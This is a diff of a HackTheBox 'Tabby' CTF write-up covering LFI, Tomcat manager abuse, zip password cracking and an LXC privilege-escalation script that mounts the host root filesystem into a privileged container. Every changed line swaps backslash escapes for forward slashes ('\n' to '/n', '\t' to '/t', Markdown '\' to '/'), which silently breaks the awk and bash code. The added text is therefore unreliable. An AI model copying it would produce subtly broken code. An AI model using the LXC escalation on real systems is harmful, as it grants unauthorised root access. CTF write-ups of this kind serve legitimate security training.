@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Tabby HackTheBox Easy Linux machine writeup covering local file inclusion
   (LFI), abusing Tomcat Virtual Host Manager, abusing Tomcat Text-Based Manager
@@ -151,7 +151,7 @@ awk 'NR>1 {
     port = strtonum("0x" addr_port[2]);
     
     # Imprime el resultado en formato IP:Puerto
-    printf "%s:%d\n", ip, port;
+    printf "%s:%d/n", ip, port;
 }'
 ```
 
@@ -244,7 +244,7 @@ stty rows 44 columns 184
 
 ## Privilege Escalation:
 
-**Exploring the `/var/www/html`** folder\
+**Exploring the `/var/www/html`** folder/
 By examining the contents of this folder, we discover a folder `files` containing a save file: `16162020_backup.zip`.
 
 **Transferring the `.zip` file to the local machine**
@@ -259,7 +259,7 @@ python3 -m http.server 655
 
 ### Brute Force .zip File:
 
-**Decompression of file `.zip` - Password Bruteforce**\
+**Decompression of file `.zip` - Password Bruteforce**/
 The `.zip` file is password protected.
 
 <figure><img src="../../../.gitbook/assets/image (1148).png" alt="" width="563"><figcaption></figcaption></figure>
@@ -283,7 +283,7 @@ zip2john 16162020_backup.zip > hash
 
 <figure><img src="../../../.gitbook/assets/image (1150).png" alt=""><figcaption></figcaption></figure>
 
-**Content decompression and analysis**\
+**Content decompression and analysis**/
 Use the password to unpack the archive:
 
 <figure><img src="../../../.gitbook/assets/image (1151).png" alt="" width="563"><figcaption></figcaption></figure>
@@ -315,15 +315,15 @@ This script allows you to exploit the LXC vulnerability to execute commands with
 <pre class="language-bash"><code class="lang-bash">#!/usr/bin/env bash
 
 <strong>function helpPanel(){
-</strong>  echo -e "\nUsage:"
-  echo -e "\t[-f] Filename (.tar.gz alpine file)"
-  echo -e "\t[-h] Show this help panel\n"
+</strong>  echo -e "/nUsage:"
+  echo -e "/t[-f] Filename (.tar.gz alpine file)"
+  echo -e "/t[-h] Show this help panel/n"
   exit 1
 }
 
 function createContainer(){
   lxc image import $filename --alias alpine &#x26;&#x26; lxd init --auto
-  echo -e "[*] Listing images...\n" &#x26;&#x26; lxc image list
+  echo -e "[*] Listing images.../n" &#x26;&#x26; lxc image list
   lxc init alpine privesc -c security.privileged=true
   lxc config device add privesc giveMeRoot disk source=/ path=/mnt/root recursive=true
   lxc start privesc
@@ -332,7 +332,7 @@ function createContainer(){
 }
 
 function cleanup(){
-  echo -en "\n[*] Removing container..."
+  echo -en "/n[*] Removing container..."
   lxc stop privesc &#x26;&#x26; lxc delete privesc &#x26;&#x26; lxc image delete alpine
   echo " [√]"
 }
